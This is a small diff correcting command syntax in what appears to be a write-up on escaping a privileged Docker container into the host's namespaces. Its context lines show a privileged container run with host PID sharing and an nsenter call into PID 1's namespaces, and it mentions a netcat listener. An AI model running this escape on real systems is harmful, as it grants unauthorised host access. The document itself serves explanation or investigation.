@@ -14,7 +14,7 @@ spawn a shell with the host's namespaces, and created a `netcat` listener to hav
 
 ```sh
 # start up a new privileged container to allow the namespace escape
-$ docker run --privileged --pid=host --userns=host --rm --it ubuntu
+$ docker run --privileged --pid=host --userns=host --rm -it ubuntu
 # the container is able to view the host processes
 root@feea595a3c86:/$ ps aux
 USER    PID %CPU    %MEM    VSZ     RSS     TTY STAT    START   TIME    COMMAND
@@ -45,7 +45,7 @@ From another terminal, we can review host the namespaces for each of these proce
 
 ```sh
 # view system cgroups to group all the container's processes
-$ sudo systemd-cgls -u docker-feea595a3c86.scope
+$ sudo systemd-cgls -u docker-feea595a3c86.scope --no-pager
 Unit docker-feea595a3c86.scope (/system.slice/docker-feea595a3c86.scope):
 |--45467 /bin/bash
 |--45566 nsenter -t 1 --mount --uts --ipc --net --pid -- bash -l
